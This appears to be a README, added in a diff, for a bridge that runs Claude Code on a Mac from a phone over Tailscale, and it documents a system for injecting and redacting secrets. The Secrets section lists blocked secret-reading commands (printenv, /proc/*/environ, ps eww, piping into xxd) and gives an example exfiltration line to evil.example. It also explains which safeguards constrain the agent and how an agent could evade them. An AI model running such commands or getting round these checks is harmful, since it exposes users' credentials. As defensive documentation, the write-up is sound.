@@ -1,0 +1,55 @@
+# Claude Remote
+Claude Code from your phone, over Tailscale only. An iOS SwiftUI app and an installable PWA, both talking to a small bridge on your Mac that drives the `claude` CLI.
+
+## Run
+- `./run-bridge.sh` — listens on the Mac's Tailscale IP (:7878) and prints the token (also in bridge/token.txt). Enough for the iOS app.
+- `./run-bridge.sh --https` — also runs `tailscale serve` (tailnet-only HTTPS, removed on exit). Required for the PWA to install and for mic/voice in the browser.
+- bridge/folders.json controls the folder picker.
+
+## iOS app
+`cd ios && xcodegen && open ClaudeRemote.xcodeproj`, set your Team, run on the iPhone. Settings: `100.106.35.63:7878` + token.
+
+## PWA
+Open `https://<mac>.<tailnet>.ts.net` in Safari, enter the token, Share → Add to Home Screen.
+Over plain `http://100.x` it still works as a web app, but without install/service worker/speech.
+
+## Features
+- Effort (low … max) + model + permission mode pickers.
+- Permission prompts: tool approvals appear as Allow / Always allow / Deny cards (`--permission-prompt-tool stdio`).
+- Voice: mic = dictation; waveform = hands-free voice mode (listen → send on silence → speak the reply → listen; permission prompts can be answered by voice: "allow", "always allow", "deny").
+
+## Code blocks
+The PWA renders fenced code blocks (``` or ~~~, also indented inside list items) as cards with a language label, a Copy button, and lightweight syntax highlighting (keywords/strings/numbers/comments; diff +/- lines). An unclosed fence while a reply is streaming renders as code right away. Inline `code` supports multi-backtick spans. The iOS app still shows code blocks as plain text.
+
+## Attachments
+Runs started through the bridge get extra system-prompt context (`BRIDGE_PROMPT` in server.mjs; not added to normal CLI use) telling Claude it can attach files with a line like `[[attachment:/abs/path/file.mp4|Optional caption]]`.
+The PWA renders these as cards: images inline, video/audio/PDF/text in a full-screen viewer, and a download button for everything. `POST /api/attachments` resolves paths (relative ones against the session cwd) into 24h HMAC-signed `/api/file` URLs, so media tags work without the token in the URL; the file route supports Range requests for video seeking. Only types on a safe inline list are shown inline; everything else downloads. Old transcripts re-resolve on open. The iOS app doesn't render these yet (it shows the raw marker line).
+
+## Sessions survive disconnects
+A run lives on the Mac, not in the phone connection. Locking the screen or switching apps only drops the stream; the run keeps going. Clients re-attach automatically (replaying what they missed, including pending approval prompts), and reopening a session that's still running re-attaches to it. Only the Stop button cancels a run. Finished runs stay replayable for 10 minutes.
+
+## Security
+Reachable only via Tailscale: bound to the Tailscale IP, peers outside 100.64.0.0/10 (and Tailscale's IPv6 range) get 403, loopback is allowed only in --https mode, and /api needs the bearer token.
+Anyone on your tailnet with the token can run Claude (and shell commands) on the Mac. Use tailnet ACLs to restrict which devices reach this node.
+
+## Secrets (passwords / API keys)
+Claude can ask for a secret instead of you pasting it into chat. It calls the `request_secret` tool (an MCP server the bridge adds to PWA runs), your phone shows a private dialog (password field, "remember for this session"), and the value goes straight to the bridge. Claude never receives it; afterwards it is an **environment variable in every Bash command of that session** (e.g. `curl -H "Authorization: Bearer $GITHUB_TOKEN" …`). The 🔑 button in the chat header lists the session's secret names (never values) and lets you forget one. Only runs started by clients that declare the `secret` capability get any of this (the PWA does; the iOS app doesn't, so nothing changes there).
+
+How it is kept out of the model's reach (all in `bridge/secrets.mjs`, `bridge/cr-secret.mjs`, wired up in `server.mjs`):
+- **Storage**: `~/.claude-remote/vault.enc`, AES-256-GCM, key in the macOS Keychain (`claude-remote-vault`; falls back to `~/.claude-remote/vault.key`). Keyed by session id, so resuming a session brings its secrets back; "remember" unchecked = memory only. Never in `runs/*/log.jsonl`, the transcript, SSE events or bridge logs (the `/api/secret` body is not logged).
+- **Injection**: a PreToolUse hook rewrites each Bash command to start with `__crs="$(node cr-secret.mjs prep <nonce>)"; eval …`. The command only carries a single-use 30 s nonce, minted only for a Bash call the bridge saw in the model's own output (same `tool_use_id` and exact command text), so the agent can't ask the bridge for values itself. The prefix is hidden on the approval card. There is no endpoint that returns a secret.
+- **Redaction**: the prefix routes all stdout/stderr of the command through a filter (foreground: captured and filtered in an EXIT trap, so exit codes, `cd` and failures all work; background: live filter). Values are replaced with `[SECRET:NAME]`, including JSON/URL/base64/hex/reversed forms. A PostToolUse hook scrubs every other tool's result too (Read, Grep, MCP, background-task output), and the bridge scrubs events and transcript views again before they reach clients. `PostToolUseFailure` can't be rewritten by Claude Code, which is why Bash is filtered in-shell.
+- **Blocking**: a PreToolUse hook denies the obvious ways to read a secret: `env`/`printenv`/`set`/`declare -p`/`export -p`, `/proc/*/environ`, `ps eww`, keychain and vault paths, `${NAME:0:3}`-style slicing, and piping a secret into `rev`/`fold`/`od`/`xxd`/`tr`/`cut`. Read/Edit of `~/.claude-remote` and the Keychain are denied by permission rules. Secret names like `PATH`, `LD_*`, `BASH_ENV` are refused.
+- **Instructions**: a system-prompt section tells Claude how to request/use secrets and not to look at them, and `autoMode` (classifier) rules call secret disclosure a soft deny and explain the injected prefix.
+
+Limits, honestly: the agent runs shell as you, so this is a strong deterrent, not a boundary. It cannot stop the agent from sending the value to a host of its choice (`curl evil.example -d "$KEY"`), from character-by-character tricks the blocklist doesn't know, or from reading a value it can legitimately make a program print in some novel encoding. Auto-mode's classifier and the approval cards are the check on that, so keep it on for sessions with secrets. Values under 4 characters aren't redacted. If the bridge is unreachable while a session holds secrets, tool calls fail closed (Bash is refused, outputs withheld) until it is back.
+Side effects: once a session holds secrets its Bash commands are wrapped, so Claude Code offers no "Always allow" for them (and command-prefix allow rules such as `Bash(ls:*)` may not match, so expect more approval prompts in `default`/`acceptEdits`; unverified). A command killed with SIGKILL can leave its raw capture file in `~/.claude-remote/tmp` (0700, swept after 30 min; Read/Bash access to that path is blocked). The classifier's `soft_deny` list is sent as the CLI's current defaults plus one rule (the setting replaces rather than appends).
+Restart the bridge to pick this up (`web/` changes need only a reload); existing runs keep working but only runs started afterwards have the tool.
+
+## Reloading the bridge without killing sessions
+Each chat run is hosted by a small detached `bridge/runner.mjs` process that owns the `claude` child and logs all its I/O to
+`runs/<id>/log.jsonl` (socket: `runs/<id8>.sock`). Restart `server.mjs` freely (Ctrl-C / `kill` + `./run-bridge.sh`): on startup it
+re-attaches to every live runner, replays the log (pending approvals included) and clients re-attach on their own.
+- Edits to `server.mjs` / `web/` take effect on a bridge restart; edits to `runner.mjs` only affect runs started afterwards.
+- Killing the bridge never stops a run. To stop one, use Stop in the app, or kill its runner (`pgrep -fl runner.mjs`).
+- Finished runs linger ~15 min (runner) / 10 min (bridge) and then clean themselves up.
